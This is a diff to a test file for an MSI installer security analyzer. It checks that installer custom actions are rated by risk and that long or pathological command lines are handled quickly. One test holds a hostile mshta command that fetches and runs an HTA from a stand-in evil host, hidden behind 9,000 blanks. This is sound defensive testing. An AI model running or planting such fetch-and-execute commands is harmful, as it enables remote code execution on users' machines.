@@ -105,6 +105,14 @@ test('the fixture database decodes, and its custom actions decide the tier', () 
   assert.match(Buffer.from(inline.read()).toString('utf8'), /WScript\.Shell/);
 });
 
+// The fixture's database with its CustomAction table replaced by `rows`.
+function withRows(rows) {
+  const m = new ctx.MsiRenderer();
+  const table = m._readTable.bind(m);
+  m._readTable = (ole, db, name) => (name === 'CustomAction' ? rows : table(ole, db, name));
+  return m.analyzeForSecurity(ab(read('windows-installers/script-custom-action.msi')), 'x.msi');
+}
+
 test('being an installer is not a verdict: no custom actions, no rating', () => {
   const f = r.analyzeForSecurity(ab(read('windows-installers/example.msi')), 'e.msi');
   assert.equal(f.risk, 'low');
@@ -160,4 +168,27 @@ test('hostile: 5,000 set-property rows sharing one 120 KB string build no string
   const p = r._assessCustomAction({ Action: 'Exe', Type: 0x32, Source: 'P', Target: big }, Object.assign({}, ctx, { props: new Map([['P', big]]) }));
   assert.equal(p.command.length, 64 * 1024);
   assert.match(p.note, new RegExp('of ' + (2 * big.length + 1).toLocaleString('en-US') + ' characters'));
+});
+
+test('a command line is rated on all it keeps; past the cap the analysis says the rest was not rated', () => {
+  const ctx = { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() };
+  // 9,000 blanks before mshta and a URL: still downloads and runs.
+  const pad = r._assessCustomAction({ Action: 'Pad', Type: 0x22, Source: 'TempFolder', Target: ' '.repeat(9000) + 'mshta http://evil.example.invalid/a.hta' }, ctx);
+  assert.equal(pad.severity, 'critical');
+  assert.equal(pad.cutFrom, 0);
+  // Hostile: shapes the patterns retry on, 64 KiB each, rated fast.
+  const K = 64 * 1024;
+  for (const t of ['-c' + ' '.repeat(K), '\\\\' + 'a'.repeat(K), '-enc' + 'a'.repeat(K), ' /c' + ' '.repeat(K),
+    'start' + ' /x'.repeat(K / 3), ('-c ' + ' '.repeat(100)).repeat(600), 'powershell' + ' -e '.repeat(K / 4)]) {
+    const t0 = Date.now();
+    r._assessCommandLine(t.slice(0, K));
+    assert.ok(Date.now() - t0 < 500, JSON.stringify(t.slice(0, 12)) + ': ' + (Date.now() - t0) + ' ms');
+  }
+  // Past the cap: the analysis says the rest was not rated.
+  const big = r._assessCustomAction({ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: 'x'.repeat(K + 10) }, ctx);
+  assert.equal(big.cutFrom, K + 10);
+  const f = withRows([{ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: 'x'.repeat(K + 10) }]);
+  assert.ok(f.externalRefs.some(x => x.severity === 'medium'
+    && /^Analysis incomplete: the command line of custom action "Big" was rated on its first 65,536 characters \(the rest of its 65,546 was not read\)$/.test(x.url)),
+  JSON.stringify(f.externalRefs.map(x => x.url)).slice(0, 600));
 });
